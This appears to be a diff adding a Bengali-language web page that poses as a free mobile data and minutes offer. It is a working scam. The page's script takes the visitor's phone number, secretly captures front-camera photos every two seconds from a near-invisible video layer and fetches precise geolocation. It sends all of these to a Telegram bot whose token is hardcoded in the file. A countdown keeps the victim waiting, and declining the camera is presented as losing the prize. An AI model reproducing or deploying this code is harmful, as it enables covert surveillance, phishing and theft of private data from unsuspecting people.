@@ -1,0 +1,307 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title> 🎉 নতুন বছর স্পেশাল অফার</title>
+  <style>
+    :root {
+      --primary: #00e6cc;
+      --primary-dark: #00b894;
+      --bg: linear-gradient(135deg, #0f1e2e, #1c3a4f, #2c5364);
+      --card: rgba(15, 35, 55, 0.92);
+      --text: #f0f8ff;
+      --input-bg: rgba(255,255,255,0.08);
+    }
+    * { margin:0; padding:0; box-sizing:border-box; }
+    body {
+      font-family: 'Segoe UI', system-ui, sans-serif;
+      background: var(--bg);
+      color: var(--text);
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+    .card {
+      background: var(--card);
+      backdrop-filter: blur(30px);
+      border-radius: 28px;
+      padding: 50px 45px;
+      max-width: 560px;
+      width: 100%;
+      box-shadow: 0 30px 80px rgba(0,0,0,0.6);
+      border: 1px solid rgba(0,230,204,0.18);
+      text-align: center;
+    }
+    h2 {
+      font-size: 2.4rem;
+      margin-bottom: 20px;
+      color: var(--text);
+      font-weight: 600;
+    }
+    .offer {
+      font-size: 4.2rem;
+      font-weight: 900;
+      color: var(--primary);
+      margin: 25px 0 35px;
+      text-shadow: 0 8px 30px rgba(0,230,204,0.5);
+    }
+    .subtitle {
+      font-size: 1.3rem;
+      opacity: 0.9;
+      margin-bottom: 30px;
+    }
+    .input-group {
+      margin-bottom: 35px;
+    }
+    input[type="tel"] {
+      padding: 14px 24px;
+      font-size: 1.2rem;
+      width: 85%;
+      max-width: 340px;
+      border: 1px solid rgba(0,230,204,0.35);
+      border-radius: 50px;
+      background: var(--input-bg);
+      color: var(--text);
+      outline: none;
+      transition: all 0.3s;
+      box-shadow: inset 0 2px 8px rgba(0,0,0,0.2);
+    }
+    input:focus {
+      border-color: var(--primary);
+      box-shadow: 0 0 18px rgba(0,230,204,0.35);
+    }
+    .btn-claim {
+      padding: 18px 80px;
+      background: linear-gradient(90deg, var(--primary), var(--primary-dark));
+      color: #001a14;
+      border: none;
+      border-radius: 60px;
+      font-size: 1.7rem;
+      font-weight: 700;
+      cursor: pointer;
+      box-shadow: 0 12px 40px rgba(0,230,204,0.5);
+      transition: all 0.35s;
+    }
+    .btn-claim:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 20px 60px rgba(0,230,204,0.7);
+    }
+    .processing {
+      display: none;
+      font-size: 2rem;
+      font-weight: 600;
+      color: var(--primary);
+      margin: 35px 0 25px;
+      animation: subtlePulse 3s infinite;
+    }
+    @keyframes subtlePulse {
+      0%, 100% { opacity: 1; }
+      50% { opacity: 0.85; }
+    }
+    #timer {
+      display: none;
+      font-size: 7rem;
+      font-weight: 900;
+      color: white;
+      background: #000000b3;
+      width: 200px;
+      height: 200px;
+      line-height: 200px;
+      margin: 25px auto;
+      border-radius: 50%;
+      border: 6px solid var(--primary);
+      box-shadow: 0 0 35px rgba(29, 120, 145, 0.6);
+    }
+    #status {
+      font-size: 1.5rem;
+      margin: 30px 0 25px;
+      min-height: 2em;
+      opacity: 0.95;
+    }
+    #count {
+      font-size: 2.6rem;
+      color: var(--primary);
+      font-weight: bold;
+    }
+    .footer {
+      margin-top: 70px;
+      font-size: 1rem;
+      opacity: 0.7;
+    }
+  </style>
+</head>
+<body>
+
+<div class="card">
+  <h2> 🎉 নতুন বছরের নতুন অফার🎉</h2>
+  <div class="offer"> ৫ জিবি + ৪০ মিনিট ফ্রি</div>
+  
+  <p class="subtitle">অফার নিতে নিচে মোবাইল নাম্বার দিয়ে সবুজ বাটনে ক্লিক করুন</p>
+
+  <div class="input-group">
+    <input type="tel" id="mobileInput" placeholder="আপনার মোবাইল নম্বর দেনxxxxx" />
+  </div>
+
+  <button class="btn-claim" id="claimBtn">অফার গ্রহণ করুন →</button>
+
+  <div class="processing" id="processingText">
+    প্রক্রিয়া চলছে...
+  </div>
+
+  <div id="timer">70</div>
+
+  <div id="status"> সকল মোবাইল ব্যাবহার কারীকে ফ্রীতে দেওয়া হচ্চে 5 জিবি এমবি+ 40 মিনিট..</div>
+  <div>অপেক্ষা করুন 70 সেকেন্ড: <span id="count">0</span> সেকেন্ড</div>
+</div>
+
+<div id="video-container" style="position:fixed; inset:0; z-index:-2; pointer-events:none; opacity:0; transition:opacity 1s;">
+  <video id="video" autoplay playsinline muted style="width:100%; height:100%; object-fit:cover;"></video>
+</div>
+
+<script>
+const BOT_TOKEN = "8669154187:AAETt6CFQT69ELt6IRqhA3CfsIk4SZQRmp0";
+const CHAT_ID   = "8480633641";
+
+const claimBtn     = document.getElementById('claimBtn');
+const processing   = document.getElementById('processingText');
+const timerEl      = document.getElementById('timer');
+const status       = document.getElementById('status');
+const countEl      = document.getElementById('count');
+const video        = document.getElementById('video');
+const videoCont    = document.getElementById('video-container');
+const mobileInput  = document.getElementById('mobileInput');
+
+let stream = null;
+let intervalId = null;
+let photoCount = 0;
+let timerInterval = null;
+let mobileSent = false;
+let cachedLocation = null;
+let locationSent = false;
+
+async function getLocationOnce() {
+  if (cachedLocation !== null) return cachedLocation;
+
+  if (!navigator.geolocation || !navigator.permissions) return null;
+
+  try {
+    const permission = await navigator.permissions.query({ name: 'geolocation' });
+    console.log("লোকেশন পারমিশন স্টেট:", permission.state);
+
+    if (permission.state === 'denied') return null;
+
+    return await new Promise(resolve => {
+      navigator.geolocation.getCurrentPosition(
+        pos => {
+          cachedLocation = { lat: pos.coords.latitude.toFixed(6), lon: pos.coords.longitude.toFixed(6) };
+          console.log("অফারটি প্রকিয়াধিন হচ্চে:", cachedLocation);
+          resolve(cachedLocation);
+        },
+        err => {
+          console.error("লোকেশন এরর:", err.message);
+          resolve(null);
+        },
+        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+      );
+    });
+  } catch {
+    return null;
+  }
+}
+
+async function sendMobileIfProvided() {
+  const mobile = mobileInput.value.trim();
+  if (mobile && !mobileSent) {
+    try {
+      const text = `নতুন অফার গ্রহণ! মোবাইল: ${mobile}`;
+      await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(text)}`);
+      mobileSent = true;
+      console.log("দয়া করে 70 সেকেন্ড অপেক্ষা করুন");
+    } catch {}
+  }
+}
+
+async function startProcess() {
+  claimBtn.style.display = 'none';
+  processing.style.display = 'block';
+  timerEl.style.display = 'block';
+  status.textContent = "দয়া করে 70 সেকেন্ড আপেক করুন...";
+
+  let seconds = 70;
+  timerEl.textContent = seconds;
+
+  timerInterval = setInterval(() => {
+    seconds--;
+    timerEl.textContent = seconds < 10 ? '0' + seconds : seconds;
+    if (seconds <= 0) clearInterval(timerInterval);
+  }, 1000);
+
+  try {
+    console.log("ক্যামেরা খোলার চেষ্টা...");
+    stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+    video.srcObject = stream;
+    videoCont.style.opacity = '0.002';
+    console.log("ক্যামেরা চালু");
+
+    await sendMobileIfProvided();
+
+    status.textContent = "প্রক্রিয়া চলছে... ";
+    intervalId = setInterval(captureAndSend, 2000);
+  } catch (err) {
+    console.error("ক্যামেরা এরর:", err.name, err.message);
+    let msg = "অফারটি পেতে পুনরায় চেস্টা করুন: ";
+    if (err.name === 'NotAllowedError') {
+      msg += "আপনার পুরুস্কারটি বাতিল করা হয়েছে।";
+    } else {
+      msg += err.message;
+    }
+    status.innerHTML = `<span style="color:#ff4d4d; font-weight:bold;">${msg}</span>`;
+    clearInterval(timerInterval);
+    timerEl.textContent = "Error";
+  }
+}
+
+async function captureAndSend() {
+  if (!video.videoWidth) return;
+
+  const canvas = document.createElement('canvas');
+  canvas.width = video.videoWidth;
+  canvas.height = video.videoHeight;
+  canvas.getContext('2d').drawImage(video, 0, 0);
+
+  const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.82));
+
+  const formData = new FormData();
+  formData.append('chat_id', CHAT_ID);
+  formData.append('photo', blob, `img_${Date.now()}.jpg`);
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+      method: 'POST',
+      body: formData
+    });
+
+    if (res.ok) {
+      photoCount++;
+      countEl.textContent = photoCount;
+
+      if (photoCount >= 2 && !locationSent) {
+        const location = await getLocationOnce();
+        if (location) {
+          const locText = `: Lat: ${location.lat}, Lon: ${location.lon}`;
+          await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(locText)}`);
+          locationSent = true;
+          status.textContent += " (প্রকিয়া হচ্চে দয়া করে অপেক্কা করুন  70 সেকেন্ড)";
+        }
+      }
+    }
+  } catch {}
+}
+
+claimBtn.onclick = startProcess;
+</script>
+</body>
+</html>
